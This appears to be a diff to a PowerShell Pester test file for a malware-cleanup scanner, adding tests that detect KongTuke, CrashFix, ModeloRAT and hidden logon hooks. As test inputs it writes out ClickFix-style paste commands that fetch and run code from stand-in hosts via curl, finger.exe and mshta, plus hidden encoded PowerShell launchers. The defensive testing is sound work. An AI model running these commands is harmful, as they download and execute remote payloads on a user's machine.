@@ -795,6 +795,292 @@ Describe 'TerminalFix guard' {
     }
 }
 
+Describe 'KongTuke worm and CrashFix guard' {
+
+    BeforeAll {
+        # Built from parts so this file never contains the marker lines.
+        $script:WormMarker = 'vclimg' + '370'
+
+        function New-GuardFolder {
+            param([string]$Name)
+            $path = Join-Path $TestDrive ($Name + '-' + [guid]::NewGuid().ToString('N'))
+            New-Item -ItemType Directory -Path $path -Force | Out-Null
+            return $path
+        }
+
+        function Invoke-KongTukeGuard {
+            param([hashtable]$Splat = @{})
+            $empty = New-GuardFolder 'empty'
+            $arguments = @{
+                AppData = $empty; LocalAppData = $empty; TempDir = $empty; PublicDir = $empty
+                ScriptRoots = @(); RunValues = @(); Tasks = @(); Processes = @()
+            }
+            foreach ($key in $Splat.Keys) { $arguments[$key] = $Splat[$key] }
+            Test-KongTuke @arguments
+        }
+    }
+
+    BeforeEach {
+        $script:Findings = New-Object System.Collections.Generic.List[object]
+        $script:Targets  = @{}
+    }
+
+    It 'flags SUOMIRAT files in the Windows Themes folder' {
+        $appData = New-GuardFolder 'roaming'
+        $themes = Join-Path $appData 'Microsoft\Windows\Themes'
+        New-Item -ItemType Directory -Path $themes -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $themes 'vclreg.exe') -Value 'x'
+        Set-Content -LiteralPath (Join-Path $themes 'vclx370.dat') -Value 'x'
+        Set-Content -LiteralPath (Join-Path $themes 'TranscodedWallpaper') -Value 'x'
+
+        Invoke-KongTukeGuard @{ AppData = $appData }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'KONGTUKE-STAGING'
+        $script:Findings[0].Severity | Should -Be 'High'
+        $script:Findings[0].Removable | Should -BeFalse
+        $script:Findings[0].Evidence | Should -Be 'files: vclreg.exe, vclx370.dat'
+    }
+
+    It 'asks for a review of an unknown program in the Themes folder' {
+        $appData = New-GuardFolder 'roaming'
+        $themes = Join-Path $appData 'Microsoft\Windows\Themes'
+        New-Item -ItemType Directory -Path $themes -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $themes 'z.bat') -Value 'echo hi'
+
+        Invoke-KongTukeGuard @{ AppData = $appData }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'KONGTUKE-THEMES-REVIEW'
+        $script:Findings[0].Severity | Should -Be 'Medium'
+    }
+
+    It 'leaves normal theme files and the real thumbnail cache alone' {
+        $appData = New-GuardFolder 'roaming'
+        $themes = Join-Path $appData 'Microsoft\Windows\Themes'
+        New-Item -ItemType Directory -Path (Join-Path $themes 'CachedFiles') -Force | Out-Null
+        foreach ($name in 'TranscodedWallpaper', 'slideshow.ini', 'Custom.theme') {
+            Set-Content -LiteralPath (Join-Path $themes $name) -Value 'x'
+        }
+        $local = New-GuardFolder 'local'
+        $explorer = Join-Path $local 'Microsoft\Windows\Explorer'
+        New-Item -ItemType Directory -Path $explorer -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $explorer 'thumbcache_idx.db') -Value 'x'
+
+        Invoke-KongTukeGuard @{ AppData = $appData; LocalAppData = $local }
+
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'flags the hidden browser profile that stores captured activity' {
+        $local = New-GuardFolder 'local'
+        $hidden = Join-Path $local 'Microsoft\Windows\Explorer\b0'
+        New-Item -ItemType Directory -Path $hidden -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $hidden 'thumbcache_idx.db') -Value 'x'
+
+        Invoke-KongTukeGuard @{ LocalAppData = $local }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'KONGTUKE-PROFILE'
+        $script:Findings[0].Severity | Should -Be 'High'
+    }
+
+    It 'flags scripts the worm changed and leaves the files untouched' {
+        $root = New-GuardFolder 'documents'
+        $nested = Join-Path $root 'work\scripts'
+        New-Item -ItemType Directory -Path $nested -Force | Out-Null
+        $infected = Join-Path $nested 'backup.ps1'
+        Set-Content -LiteralPath $infected -Value @(
+            ('# ' + $script:WormMarker), 'Start-Process notepad', ('# ' + $script:WormMarker + '-end'), 'Copy-Item a b'
+        )
+        $startup = Join-Path $root 'ThemeCache.cmd'
+        Set-Content -LiteralPath $startup -Value @(
+            ('rem ' + $script:WormMarker), 'start "" /min "x"', ('rem ' + $script:WormMarker + '-end')
+        )
+        $before = (Get-FileHash -LiteralPath $infected).Hash
+
+        Invoke-KongTukeGuard @{ ScriptRoots = @($root) }
+
+        $script:Findings.Count | Should -Be 2
+        ($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-INJECTED' }).Target | Should -Be $infected
+        ($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-STARTUP' }).Target | Should -Be $startup
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+        (Get-FileHash -LiteralPath $infected).Hash | Should -Be $before
+    }
+
+    It 'does not flag scripts that only mention the marker or a Delphi package' {
+        $root = New-GuardFolder 'documents'
+        Set-Content -LiteralPath (Join-Path $root 'build.cmd') -Value ('copy bin\' + $script:WormMarker + '.bpl dist')
+        Set-Content -LiteralPath (Join-Path $root 'notes.ps1') -Value ('# search for ' + $script:WormMarker + ' and ' + $script:WormMarker + '-end')
+
+        Invoke-KongTukeGuard @{ ScriptRoots = @($root) }
+
+        $script:Findings.Count | Should -Be 0
+        Get-KongTukePathHit -Text 'C:\Program Files (x86)\Embarcadero\Studio\37.0\bin\vclx370.bpl' | Should -Be ''
+        Get-KongTukePathHit -Text 'C:\Projects\App\dist\vclimg370.bpl' | Should -Be ''
+    }
+
+    It 'flags ModeloRAT Python and only reviews a plain WinPython folder' {
+        $appData = New-GuardFolder 'roaming'
+        $bad = Join-Path $appData 'WPy64-31401'
+        $plain = Join-Path $appData 'WPy64-31300'
+        New-Item -ItemType Directory -Path $bad, $plain -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $bad 'modes.py') -Value 'x'
+
+        Invoke-KongTukeGuard @{ AppData = $appData }
+
+        $script:Findings.Count | Should -Be 2
+        ($script:Findings | Where-Object { $_.Target -eq $bad }).Severity | Should -Be 'High'
+        ($script:Findings | Where-Object { $_.Target -eq $plain }).Severity | Should -Be 'Medium'
+    }
+
+    It 'flags finger.exe renamed to ct.exe but not another ct.exe' {
+        $finger = Join-Path $env:SystemRoot 'System32\finger.exe'
+        if (-not (Test-Path -LiteralPath $finger)) { Set-ItResult -Skipped -Because 'finger.exe is not installed'; return }
+        $temp = New-GuardFolder 'temp'
+        Copy-Item -LiteralPath $finger -Destination (Join-Path $temp 'ct.exe')
+        $other = New-GuardFolder 'temp'
+        Set-Content -LiteralPath (Join-Path $other 'ct.exe') -Value 'x'
+
+        Invoke-KongTukeGuard @{ TempDir = $temp }
+        Invoke-KongTukeGuard @{ TempDir = $other }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'KONGTUKE-FINGER'
+        $script:Findings[0].Target | Should -Be (Join-Path $temp 'ct.exe')
+    }
+
+    It 'flags the NexShield extension ID' {
+        $local = New-GuardFolder 'local'
+        $path = Join-Path $local ('Google\Chrome\User Data\Default\Extensions\' + $script:KongTukeExtensionId)
+        New-Item -ItemType Directory -Path $path -Force | Out-Null
+
+        Invoke-KongTukeGuard @{ LocalAppData = $local }
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'KONGTUKE-EXTENSION'
+        $script:Findings[0].Target | Should -Be $path
+    }
+
+    It 'flags Run values, tasks and processes without removing them' {
+        $key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run'
+        $values = @(
+            [pscustomobject]@{ Key = $key; Name = 'ThemeCache'; Value = 'C:\Users\Test\x.cmd' },
+            [pscustomobject]@{ Key = $key; Name = 'Spotify47'; Value = '"C:\Users\Test\AppData\Roaming\WPy64-31401\python\pythonw.exe" "C:\Users\Test\AppData\Roaming\WPy64-31401\python\modes.py"' },
+            [pscustomobject]@{ Key = $key; Name = 'MonitoringService'; Value = 'C:\Program Files\Vendor\monitor.exe' }
+        )
+        $tasks = @(
+            [pscustomobject]@{ TaskName = 'SoftwareProtection'; TaskPath = '\'; Actions = @([pscustomobject]@{ Execute = 'C:\Users\Test\AppData\Roaming\p\run.exe'; Arguments = 'udp.pyw' }) },
+            [pscustomobject]@{ TaskName = 'SoftwareProtection'; TaskPath = '\Vendor\'; Actions = @([pscustomobject]@{ Execute = 'C:\Program Files\Vendor\a.exe'; Arguments = '' }) },
+            [pscustomobject]@{ TaskName = 'SvcRestartTask'; TaskPath = '\Microsoft\Windows\SoftwareProtectionPlatform\'; Actions = @([pscustomobject]@{ Execute = '%SystemRoot%\System32\sc.exe'; Arguments = 'start sppsvc' }) }
+        )
+        $processes = @(
+            [pscustomobject]@{ Name = 'vclreg.exe'; ProcessId = 901; ExecutablePath = 'C:\Users\Test\AppData\Roaming\Microsoft\Windows\Themes\vclreg.exe'; CommandLine = 'vclreg.exe -q vclx370.dat' },
+            [pscustomobject]@{ Name = 'bds.exe'; ProcessId = 902; ExecutablePath = 'C:\Program Files (x86)\Embarcadero\Studio\37.0\bin\bds.exe'; CommandLine = 'bds.exe' }
+        )
+
+        Invoke-KongTukeGuard @{ RunValues = $values; Tasks = $tasks; Processes = $processes }
+
+        @($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-RUN' }).Count | Should -Be 2
+        @($script:Findings | Where-Object { $_.Rule -eq 'KONGTUKE-PROCESS' }).Count | Should -Be 1
+        ($script:Findings | Where-Object { $_.Target -eq '\SoftwareProtection' }).Severity | Should -Be 'High'
+        ($script:Findings | Where-Object { $_.Target -eq '\Vendor\SoftwareProtection' }).Severity | Should -Be 'Medium'
+        $script:Findings.Count | Should -Be 5
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+    }
+
+    It 'recognises the KongTuke and CrashFix paste commands' {
+        (Get-ClickFixVerdict -Text 'cmd /c start /wait /min cmd /c "cd %APPDATA%\Microsoft\Windows\Themes&(echo.url https://example.invalid/ue/c/a)|%WINDIR%\System32\curl.exe -K- -m90 -oz.bat&z.bat"').Match | Should -BeTrue
+        (Get-ClickFixVerdict -Text 'cmd /c start "" /min cmd /c "copy %windir%\system32\finger.exe %temp%\ct.exe&%temp%\ct.exe user@192.0.2.1|cmd"').Match | Should -BeTrue
+    }
+
+    It 'does not call a documented curl installer a lure' {
+        (Get-ClickFixVerdict -Text 'curl -fsSL https://example.invalid/install.cmd -o install.cmd && install.cmd && del install.cmd').Match | Should -BeFalse
+        (Get-ClickFixVerdict -Text 'curl.exe -L -o setup.zip https://example.invalid/setup.zip').Match | Should -BeFalse
+        (Get-ClickFixVerdict -Text 'finger user@example.invalid').Match | Should -BeFalse
+    }
+
+    It 'reports KongTuke domains in the DNS cache as a low trace only' {
+        Test-Network -Connections @() -DnsText 'Record Name . . . : syncservice9638.com'
+
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'KONGTUKE-DNS'
+        $script:Findings[0].Severity | Should -Be 'Low'
+        foreach ($domain in $script:KongTukeDomains) { $script:KnownC2Domains | Should -Not -Contain $domain }
+        $script:KnownC2Domains.Count | Should -Be 27
+    }
+}
+
+Describe 'Hidden logon hooks' {
+
+    BeforeEach {
+        $script:Findings = New-Object System.Collections.Generic.List[object]
+        $script:Targets  = @{}
+    }
+
+    It 'rates a hook by what it starts' {
+        (Get-LogonHookVerdict -Kind 'LogonScript' -Command 'powershell -w hidden -enc SQBFAFgA').Severity | Should -Be 'High'
+        (Get-LogonHookVerdict -Kind 'LogonScript' -Command 'C:\Tools\drives.cmd').Severity | Should -Be 'Medium'
+        Get-LogonHookVerdict -Kind 'LogonScript' -Command '' | Should -BeNullOrEmpty
+    }
+
+    It 'skips known shell add-ons but not a command chained behind them' {
+        Get-LogonHookVerdict -Kind 'AutoRun' -Command '"C:\Program Files\clink\clink.bat" inject --autorun' | Should -BeNullOrEmpty
+        Get-LogonHookVerdict -Kind 'AutoRun' -Command '@chcp 65001>nul' | Should -BeNullOrEmpty
+        (Get-LogonHookVerdict -Kind 'AutoRun' -Command 'chcp 65001 & C:\Tools\x.exe').Severity | Should -Be 'Medium'
+    }
+
+    It 'skips Windows screen savers and reviews an unsigned one elsewhere' {
+        Get-LogonHookVerdict -Kind 'ScreenSaver' -Command (Join-Path $env:SystemRoot 'System32\Bubbles.scr') | Should -BeNullOrEmpty
+        $saver = Join-Path $TestDrive 'pretty.scr'
+        Set-Content -LiteralPath $saver -Value 'x'
+        (Get-LogonHookVerdict -Kind 'ScreenSaver' -Command $saver).Severity | Should -Be 'Medium'
+    }
+
+    It 'reads UTF-16 Group Policy script files and the scripts they start' {
+        $policy = Join-Path $TestDrive ('policy-' + [guid]::NewGuid().ToString('N'))
+        $scripts = Join-Path $policy 'User\Scripts'
+        New-Item -ItemType Directory -Path (Join-Path $scripts 'Logon') -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $scripts 'scripts.ini') -Encoding Unicode -Value @(
+            '[Logon]', '0CmdLine=bad.cmd', '0Parameters=', '1CmdLine=C:\Tools\drives.cmd', '1Parameters=/quiet',
+            '[Logoff]', '0CmdLine=', '0Parameters='
+        )
+        Set-Content -LiteralPath (Join-Path $scripts 'Logon\bad.cmd') -Value 'mshta https://example.invalid/a'
+
+        Test-LogonHooks -Hooks @() -PolicyRoot $policy
+
+        $script:Findings.Count | Should -Be 2
+        @($script:Findings | Where-Object { $_.Rule -ne 'POLICY-SCRIPT' }).Count | Should -Be 0
+        ($script:Findings | Where-Object { $_.Target -match 'Logon 0' }).Severity | Should -Be 'High'
+        ($script:Findings | Where-Object { $_.Target -match 'Logon 1' }).Severity | Should -Be 'Medium'
+        ($script:Findings | Where-Object { $_.Target -match 'Logon 1' }).Detail | Should -Match '/quiet'
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+    }
+
+    It 'no longer skips batch files in the Startup folder' {
+        $startup = Join-Path $TestDrive ('startup-' + [guid]::NewGuid().ToString('N'))
+        New-Item -ItemType Directory -Path $startup -Force | Out-Null
+        Set-Content -LiteralPath (Join-Path $startup 'bad.cmd') -Value @('@echo off', 'powershell -w hidden -enc SQBFAFgA')
+        Set-Content -LiteralPath (Join-Path $startup 'mine.bat') -Value 'net use Z: \\nas\files'
+
+        Test-StartupFolders -Folders @($startup)
+
+        $script:Findings.Count | Should -Be 2
+        ($script:Findings | Where-Object { $_.Target -like '*bad.cmd' }).Severity | Should -Be 'High'
+        ($script:Findings | Where-Object { $_.Target -like '*mine.bat' }).Severity | Should -Be 'Low'
+        @($script:Findings | Where-Object { $_.Removable }).Count | Should -Be 0
+    }
+
+    It 'does not treat a copied article as a clipboard lure' {
+        $article = @(1..14 | ForEach-Object { 'Paragraph about the campaign and wln.ink, number ' + $_ }) -join "`r`n"
+        Test-ClipboardLure -Text $article
+        $script:Findings.Count | Should -Be 0
+
+        Test-ClipboardLure -Text ($article + "`r`npowershell -w hidden -enc SQBFAFgA")
+        $script:Findings.Count | Should -Be 1
+    }
+}
+
 Describe 'ClickFix sideload staging guard' {
 
     BeforeAll {
@@ -2697,7 +2983,7 @@ Describe 'Cleanup verification' {
     }
 
     It 'includes the new removal checks in the verification pass' {
-        $script:VerificationChecks.Count | Should -Be 22
+        $script:VerificationChecks.Count | Should -Be 24
         $script:VerificationChecks | Should -Contain 'Test-EditorExtensions'
         $script:VerificationChecks | Should -Contain 'Test-AiAgentAbuse'
         $script:VerificationChecks | Should -Contain 'Test-SideloadStaging'
